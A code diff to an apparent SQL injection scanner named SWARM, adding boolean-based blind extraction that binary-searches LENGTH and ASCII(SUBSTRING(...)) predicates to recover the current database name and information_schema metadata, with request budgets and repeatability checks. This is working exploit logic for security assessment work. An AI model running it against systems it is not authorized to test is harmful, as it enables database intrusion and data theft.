@@ -19,6 +19,7 @@ from swarm.engines.sql.signals import analyze_sql_error_signals
 
 MAX_UNION_COLUMNS = 20
 MAX_BOOLEAN_METADATA_REQUESTS = 1200
+MAX_BOOLEAN_EXPLORER_REQUESTS = 3600
 MIN_TIME_DELTA_MS = 1500
 _MARKER = "SWARM_UNION_7F3A91"
 _SENSITIVE = re.compile(r"(?:pass(?:word)?|secret|token|csrf|session|auth|cookie|api[_-]?key|credential)", re.I)
@@ -459,6 +460,7 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
     # Boolean differential across the parameter's inferred input context.
     boolean_confirmed_pair: str | None = None
     boolean_true_suffix: str | None = None
+    boolean_false_suffix: str | None = None
     boolean_false_hash: str | None = None
     boolean_pairs = _boolean_pairs(context, vendor)
     for pair_name, true_suffix, false_suffix in boolean_pairs:
@@ -475,11 +477,13 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
             and false_hashes[0] == false_hashes[1] and false_hashes[0] != base_hash):
             boolean_confirmed_pair = pair_name
             boolean_true_suffix = true_suffix
+            boolean_false_suffix = false_suffix
             boolean_false_hash = false_hashes[0]
             findings.append(_finding(url, parameter, f"Boolean SQL injection ({context.context})",
                 "high", 90, "Repeated true conditions matched baseline; repeated false conditions produced a stable differential.",
                 {"method":"GET","detection":"active_boolean_differential",
                  "technique":pair_name,"context":context.context,
+                 "boolean_true_suffix":true_suffix,"boolean_false_suffix":false_suffix,
                  "baseline_status":baseline.status_code,
                  "true_statuses":[x.status_code for x in true_obs],
                  "false_statuses":[x.status_code for x in false_obs],
@@ -1215,6 +1219,7 @@ class MySQLMetadataResult:
     tables: tuple[str, ...]
     columns: tuple[tuple[str, str], ...]
     evidence: tuple[dict, ...]
+    extraction_mode: str = "union"
 
 
 def _mysql_default_quote_style(context: SqlParameterContext) -> str:
@@ -1387,6 +1392,8 @@ def enumerate_mysql_metadata(
     probe_callback: Callable[[dict], None] | None = None,
     include_schemas: bool = True, include_tables: bool = True,
     baseline: ScannerObservation | None = None,
+    boolean_true_suffix: str | None = None,
+    boolean_false_suffix: str | None = None,
 ) -> MySQLMetadataResult:
     """Automatically infer a usable UNION shape and enumerate bounded MySQL metadata."""
     if table_name is not None and (
@@ -1422,7 +1429,8 @@ def enumerate_mysql_metadata(
 
     quote_style = _mysql_default_quote_style(context)
     visible_columns = (0,)
-    if union_columns is None:
+    boolean_mode = union_columns is None and bool(boolean_true_suffix and boolean_false_suffix)
+    if union_columns is None and not boolean_mode:
         shape = _discover_mysql_union_shape(
             selected, context,
             lambda value: request(_make_url(url, parameter, value)),
@@ -1433,17 +1441,128 @@ def enumerate_mysql_metadata(
                 "No repeatable UNION result was found across 1–20 columns and supported quoting contexts."
             )
         union_columns, visible_columns, quote_style = shape
-    if not isinstance(union_columns, int) or isinstance(union_columns, bool) or not 1 <= union_columns <= MAX_UNION_COLUMNS:
-        raise ValueError("No repeatable UNION query result was verified; metadata enumeration is inconclusive.")
-
-    else:
+    if not boolean_mode:
+        if not isinstance(union_columns, int) or isinstance(union_columns, bool) or not 1 <= union_columns <= MAX_UNION_COLUMNS:
+            raise ValueError("No repeatable UNION query result was verified; metadata enumeration is inconclusive.")
         visible_columns = _verify_mysql_union_columns(
             url, parameter, selected, context, union_columns,
             request, report,
         )
     result_column = visible_columns[0]
 
+    boolean_requests = 0
+    boolean_budget_exhausted = False
+    boolean_true_hash = None
+    boolean_false_hash = None
+    if boolean_mode:
+        if baseline is None:
+            raise ValueError("Boolean metadata extraction requires the verified assessment baseline.")
+        if (not isinstance(boolean_true_suffix, str) or not isinstance(boolean_false_suffix, str)
+                or len(boolean_true_suffix) > 96 or len(boolean_false_suffix) > 96
+                or any(ord(ch) < 0x20 for ch in boolean_true_suffix + boolean_false_suffix)):
+            raise ValueError("Persisted Boolean verification syntax is invalid.")
+        allowed_pairs = {(true_suffix, false_suffix) for _name, true_suffix, false_suffix in _boolean_pairs(context, "mysql")}
+        if (boolean_true_suffix, boolean_false_suffix) not in allowed_pairs:
+            raise ValueError("Persisted Boolean syntax does not match a supported assessment predicate pair.")
+        # Recheck the exact true/false syntax against this worker's fresh baseline.
+        baseline_hash = _digest(baseline, selected, selected)
+        control_hashes = []
+        for suffix in (boolean_true_suffix, boolean_true_suffix, boolean_false_suffix, boolean_false_suffix):
+            candidate = selected + suffix
+            observation = request(_make_url(url, parameter, candidate))
+            boolean_requests += 1
+            report(candidate, boolean_requests, observation)
+            if observation.status_code != baseline.status_code or _body_has_sql_error(
+                observation.body.decode("utf-8", errors="replace")
+            ):
+                raise ValueError("Persisted Boolean response classes did not pass repeatable worker-side verification.")
+            control_hashes.append(_digest(observation, selected, candidate))
+        if (
+            control_hashes[0] != baseline_hash or control_hashes[1] != baseline_hash
+            or control_hashes[2] != control_hashes[3] or control_hashes[2] == baseline_hash
+        ):
+            raise ValueError("Persisted Boolean response classes did not pass repeatable worker-side verification.")
+        boolean_true_hash = baseline_hash
+        boolean_false_hash = control_hashes[2]
+
+    def boolean_predicate_result(predicate: str) -> bool | None:
+        nonlocal boolean_requests, boolean_budget_exhausted
+        if boolean_requests >= MAX_BOOLEAN_EXPLORER_REQUESTS:
+            boolean_budget_exhausted = True
+            return None
+        true_literal = next((literal for literal in (
+            "'1'='1", '"1"="1', "CAST(1 AS SIGNED)=1", "(SELECT 1)=1", "1=1",
+        ) if literal in boolean_true_suffix), None)
+        if true_literal is None:
+            raise ValueError("Verified Boolean assessment syntax cannot accept metadata predicates.")
+        suffix = boolean_true_suffix.replace(true_literal, f"({predicate})", 1) + "-- "
+        candidate = selected + suffix
+        observation = request(_make_url(url, parameter, candidate))
+        boolean_requests += 1
+        report(candidate, boolean_requests, observation)
+        if observation.status_code != baseline.status_code or _body_has_sql_error(
+            observation.body.decode("utf-8", errors="replace")
+        ):
+            return None
+        digest = _digest(observation, selected, candidate)
+        if digest == boolean_true_hash:
+            return True
+        if digest == boolean_false_hash:
+            return False
+        return None
+
+    def boolean_predicate_twice(predicate: str) -> bool | None:
+        first = boolean_predicate_result(predicate)
+        second = boolean_predicate_result(predicate)
+        return first if first is not None and first == second else None
+
+    def extract_boolean_scalar(expression: str, max_length: int = 4096) -> str:
+        length = 0
+        low, high = 0, max_length
+        while low < high:
+            middle = (low + high) // 2
+            outcome = boolean_predicate_twice(f"LENGTH(COALESCE(({expression}),''))>{middle}")
+            if outcome is None:
+                raise ValueError("Boolean metadata length predicate was not repeatable or exceeded its request budget.")
+            if outcome:
+                low = middle + 1
+            else:
+                high = middle
+        length = low
+        if length == max_length:
+            overflow = boolean_predicate_twice(f"LENGTH(COALESCE(({expression}),''))>{max_length}")
+            if overflow is not False:
+                raise ValueError("Boolean metadata result exceeded the configured length bound.")
+        if length > max_length:
+            raise ValueError("Boolean metadata result exceeded the configured length bound.")
+        chars = []
+        for position in range(1, length + 1):
+            char_expr = f"ASCII(SUBSTRING(COALESCE(({expression}),''),{position},1))"
+            low, high = 32, 126
+            while low < high:
+                middle = (low + high) // 2
+                outcome = boolean_predicate_twice(f"({char_expr})>{middle}")
+                if outcome is None:
+                    raise ValueError("Boolean metadata character predicate was not repeatable or exceeded its request budget.")
+                if outcome:
+                    low = middle + 1
+                else:
+                    high = middle
+            below = boolean_predicate_twice(f"({char_expr})<32")
+            above = boolean_predicate_twice(f"({char_expr})>126")
+            if below is not False or above is not False:
+                raise ValueError("Boolean metadata character fell outside the supported printable ASCII range.")
+            chars.append(chr(low))
+        if boolean_budget_exhausted:
+            raise ValueError("Boolean metadata request budget exhausted before extraction completed.")
+        return "".join(chars)
+
     def run_query(label: str, marker: str, expression: str, repetition: int) -> str:
+        if boolean_mode:
+            raw = extract_boolean_scalar(expression, 192)
+            if not raw.startswith(marker):
+                raise ValueError(f"MySQL {label} metadata marker was not validated.")
+            return raw[len(marker):]
         value = _mysql_metadata_union_value(
             selected, context, expression, union_columns,
             quote_style=quote_style, expression_index=result_column,
@@ -1463,19 +1582,26 @@ def enumerate_mysql_metadata(
     # Listing schemas/databases does not depend on DATABASE(). The operator
     # selects a schema from this list before asking SWARM for its tables.
     if database_name is None and (include_tables or table_name is not None):
-        database_expression = "CONCAT('SWARM_DATABASE_BEGIN:',HEX(DATABASE()),':SWARM_DATABASE_END')"
-        database_value = _mysql_metadata_union_value(
-            selected, context, database_expression, union_columns,
-            quote_style=quote_style, expression_index=result_column,
-        )
-        database_observations = []
-        for attempt in (1, 2):
-            observation = request(_make_url(url, parameter, database_value))
-            report(database_value, attempt, observation)
-            database_observations.append(_mysql_database_result_value(observation, database_value))
-        if database_observations[0] is None or database_observations[0] != database_observations[1]:
-            raise ValueError("Current database could not be validated from repeatable query output.")
-        database_name = database_observations[0]
+        if boolean_mode:
+            database_hex = extract_boolean_scalar("HEX(DATABASE())", 128)
+            try:
+                database_name = bytes.fromhex(database_hex).decode("utf-8")
+            except (ValueError, UnicodeDecodeError) as exc:
+                raise ValueError("Current database could not be decoded from Boolean metadata.") from exc
+        else:
+            database_expression = "CONCAT('SWARM_DATABASE_BEGIN:',HEX(DATABASE()),':SWARM_DATABASE_END')"
+            database_value = _mysql_metadata_union_value(
+                selected, context, database_expression, union_columns,
+                quote_style=quote_style, expression_index=result_column,
+            )
+            database_observations = []
+            for attempt in (1, 2):
+                observation = request(_make_url(url, parameter, database_value))
+                report(database_value, attempt, observation)
+                database_observations.append(_mysql_database_result_value(observation, database_value))
+            if database_observations[0] is None or database_observations[0] != database_observations[1]:
+                raise ValueError("Current database could not be validated from repeatable query output.")
+            database_name = database_observations[0]
     database_name = database_name or ""
     if database_name and (
         len(database_name.encode("utf-8")) > 64 or any(ord(c) < 32 for c in database_name)
@@ -1525,6 +1651,7 @@ def enumerate_mysql_metadata(
 
     return MySQLMetadataResult(
         database_name=database_name, schemas=schemas, tables=tables, columns=columns,
+        extraction_mode="boolean" if boolean_mode else "union",
         evidence=(
             {"source": "information_schema.schemata", "limit": 50},
             {"source": "information_schema.tables", "database": database_name, "limit": 100},
